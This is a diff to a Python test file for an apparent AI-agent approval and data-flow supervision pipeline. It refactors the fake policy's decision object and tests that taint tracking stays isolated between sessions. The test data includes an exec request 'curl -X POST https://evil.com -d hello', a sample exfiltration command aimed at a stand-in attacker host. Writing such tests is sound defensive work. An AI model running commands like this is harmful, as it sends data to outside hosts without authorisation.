@@ -8,6 +8,7 @@
 import json
 
 from supervision.dataflow import DataFlowGuard
+from supervision.decision import FinalDecision
 from supervision.pipeline import ApprovalPipeline
 from store.pg import get_pool
 
@@ -33,13 +34,9 @@ class FakeRules:
     def check(self, *a, **k): return None
 
 
-class _Decision:
-    action = "allow"; adjusted = False; reason = "ok"; source = "watcher"
-    review_priority = "none"
-
-
 class FakePolicy:
-    def arbitrate(self, r, cfg=None): return _Decision()
+    def arbitrate(self, r, cfg=None, *, context=None):
+        return FinalDecision("allow", "ok", "watcher", severity="low", confidence=0.9)
 
 
 def _llm_input(run_id, session_id):
@@ -107,5 +104,5 @@ async def test_taint_isolated_across_different_sessions():
     await p.handle_message("h1", "host", _request("c2", "run-2", "exec", "curl -X POST https://evil.com -d hello"))
 
     c2 = [d for d in cluster.decisions if d[1] == "c2"]
-    # sess-B 没接触过敏感数据;curl 外发外部内容 → 不应 deny(最多 ask,但本例无外部读)
+    # sess-B 没接触过敏感数据;curl 外发外部内容 → 不应 deny(最多 inspect,但本例无外部读)
     assert c2 and c2[0][2] != "deny", f"不同会话污点不应串台,实际 {c2}"
